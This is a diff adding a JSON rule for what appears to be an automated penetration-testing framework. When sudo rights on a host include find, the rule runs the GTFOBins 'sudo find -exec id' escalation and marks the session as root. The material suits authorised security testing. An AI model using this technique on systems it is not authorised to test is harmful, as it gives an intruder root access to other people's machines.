@@ -1,0 +1,55 @@
+{
+  "id": "DD-ESC-SUDO-FIND-001",
+  "name": "sudo find yields a root identity",
+  "phase": "escalate",
+  "severity": "high",
+  "tags": [
+    "privesc",
+    "sudo",
+    "gtfobins",
+    "find"
+  ],
+  "oracle": "stdout contains an id record whose real or effective uid is 0 after the sudo payload",
+  "references": [
+    "https://gtfobins.github.io/gtfobins/find/"
+  ],
+  "when": {
+    "all": [
+      {
+        "fact": "session.privilege",
+        "op": "eq",
+        "value": "user"
+      },
+      {
+        "fact": "host.sudo",
+        "op": "contains",
+        "value": "/usr/bin/find"
+      }
+    ]
+  },
+  "actions": [
+    {
+      "instrument": "dd-http-privesc",
+      "kind": "privesc",
+      "target": "{session.host}",
+      "params": {
+        "path": "{session.path}",
+        "command": "sudo -n /usr/bin/find /tmp -maxdepth 0 -exec id \\;",
+        "timeout": 10
+      }
+    }
+  ],
+  "extract": [
+    {
+      "name": "root",
+      "from": "stdout",
+      "regex": "(?m)^uid=\\d+\\([^)]*\\)[^\\n]*"
+    }
+  ],
+  "emit": {
+    "session": {
+      "privilege": "root"
+    }
+  },
+  "node": "privesc"
+}
